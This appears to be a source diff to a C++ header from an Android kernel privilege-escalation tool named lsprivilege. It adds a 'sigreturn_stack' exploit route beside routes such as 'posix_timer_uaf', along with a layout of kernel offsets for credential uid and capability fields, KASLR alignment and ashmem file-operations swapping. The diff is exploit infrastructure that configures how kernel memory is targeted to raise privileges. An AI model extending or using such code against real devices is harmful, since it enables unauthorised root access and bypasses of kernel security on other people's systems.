@@ -43,6 +43,7 @@ namespace lsprivilege::profile {
         SelectStack = 2,
         MulticastWaiter = 3,
         PosixTimerUaf = 4,
+        SigreturnStack = 5,
     };
 
     /* Wire values for the v2 binary transport and the v1 JSON converter. */
@@ -55,6 +56,8 @@ namespace lsprivilege::profile {
             std::to_underlying(RouteKind::MulticastWaiter);
     inline constexpr uint8_t kRoutePosixTimerUaf =
             std::to_underlying(RouteKind::PosixTimerUaf);
+    inline constexpr uint8_t kRouteSigreturnStack =
+            std::to_underlying(RouteKind::SigreturnStack);
 
     /* Single native route catalog: token <-> wire value. Adding a route means
      * one entry here plus its RoutePolicy / procedure. */
@@ -68,6 +71,7 @@ namespace lsprivilege::profile {
         {"select_stack", kRouteSelectStack},
         {"multicast_waiter", kRouteMulticastWaiter},
         {"posix_timer_uaf", kRoutePosixTimerUaf},
+        {"sigreturn_stack", kRouteSigreturnStack},
     };
 
     [[nodiscard]] inline uint8_t route_kind_from_string(std::string_view name) {
@@ -119,9 +123,39 @@ namespace lsprivilege::profile {
          * devices whose DRAM base differs from the built-in default can
          * override it without a rebuild. */
         std::optional<uint64_t> kernel_phys_offset;
+        /* Image-domain base of _text. Absence falls back to the compiled
+         * KIMAGE_TEXT_BASE; a 4.14 device whose kernel image lives in another
+         * top-level region overrides it without a rebuild. */
+        std::optional<uint64_t> image_text_base;
         std::optional<uint8_t> compact_waiter;
         std::optional<uint32_t> kernelsnitch_collisions;
         std::optional<uint32_t> mm_struct_sz;
+    };
+
+    struct SigreturnLayout {
+        std::optional<int32_t> waiter_off;
+        std::optional<uint64_t> probe_low;
+        std::optional<uint64_t> probe_high;
+        std::optional<uint64_t> holder_get_fd_set_off;
+        std::optional<uint64_t> holder_core_select_off;
+        std::optional<uint64_t> holder_do_select_off;
+        std::optional<uint64_t> ashmem_misc_fops;
+        std::optional<uint64_t> ashmem_fops;
+        std::optional<uint32_t> cred_uid_off;
+        std::optional<uint32_t> cred_securebits_off;
+        std::optional<uint32_t> cred_caps_off;
+        std::optional<uint32_t> caps_slots;
+        std::optional<uint64_t> futex_wake_off;
+        std::optional<uint32_t> futex_wake_size;
+        std::optional<uint64_t> kaslr_align;
+        std::optional<uint64_t> configfs_read_off;
+        std::optional<uint64_t> configfs_write_off;
+        std::optional<uint64_t> ashmem_ioctl_off;
+        std::optional<uint64_t> ashmem_compat_ioctl_off;
+        std::optional<uint64_t> ashmem_mmap_off;
+        std::optional<uint64_t> ashmem_open_off;
+        std::optional<uint64_t> ashmem_release_off;
+        std::optional<uint64_t> noop_llseek_off;
     };
 
     struct RouteGeometry {
@@ -145,6 +179,11 @@ namespace lsprivilege::profile {
         std::optional<uint64_t> ptimer_init_user_ns;
         std::optional<uint64_t> ptimer_init_ucounts;
         std::optional<uint64_t> ptimer_init_groups;
+        /* sigreturn_stack route: the vregs overlay, the select fd_set stack
+         * table and the ashmem fops swap are all build-shaped. Every value is
+         * optional; the route rejects a selection that misses a required one
+         * instead of guessing a default. */
+        SigreturnLayout sigreturn;
     };
 
     /* Native transport representation of one Kotlin-resolved profile. */
@@ -178,6 +217,7 @@ namespace lsprivilege::profile {
     struct TcpZerocopyLayout {
         std::optional<uint8_t> compact_waiter;
     };
+
 
 
     /* Immutable runtime snapshot copied from the transport representation.
@@ -285,6 +325,19 @@ namespace lsprivilege::profile {
         LSPRIVILEGE_EXEC_U32(handoff_enforce_poll_interval_ms)
 #undef LSPRIVILEGE_EXEC_U32
 
+        /* Session settle budget: the same post-dispatch window the generic
+         * handoff probe spends (pre-dispatch plus the module and enforce poll
+         * windows). Zero when the profile carries no handoff tuning, which
+         * keeps the probe fallback instead of guessing a duration. */
+        [[nodiscard]] uint64_t session_settle_ms() const noexcept {
+            if (!loaded_) return 0;
+            return static_cast<uint64_t>(values_.execution.handoff_pre_dispatch_settle_ms) +
+                   static_cast<uint64_t>(values_.execution.handoff_module_poll_attempts) *
+                           values_.execution.handoff_module_poll_interval_ms +
+                   static_cast<uint64_t>(values_.execution.handoff_enforce_poll_attempts) *
+                           values_.execution.handoff_enforce_poll_interval_ms;
+        }
+
         [[nodiscard]] bool has_compact_waiter() const noexcept {
             return loaded_ && values_.misc.compact_waiter.value_or(0) != 0;
         }
@@ -315,6 +368,18 @@ namespace lsprivilege::profile {
 
         [[nodiscard]] TcpZerocopyLayout tcp_zerocopy_layout() const noexcept {
             return (TcpZerocopyLayout){.compact_waiter = values_.misc.compact_waiter};
+        }
+
+        [[nodiscard]] SigreturnLayout sigreturn_layout() const noexcept {
+            if (!loaded_) return SigreturnLayout{};
+            return values_.geometry.sigreturn;
+        }
+
+        /* Image-domain base of _text: the profile override when present,
+         * otherwise the compiled default supplied by the caller. */
+        [[nodiscard]] uint64_t image_text_base(uint64_t fallback) const noexcept {
+            if (!loaded_ || !values_.misc.image_text_base) return fallback;
+            return *values_.misc.image_text_base;
         }
 
         [[nodiscard]] uint32_t or_default(uint32_t value, uint32_t fallback)
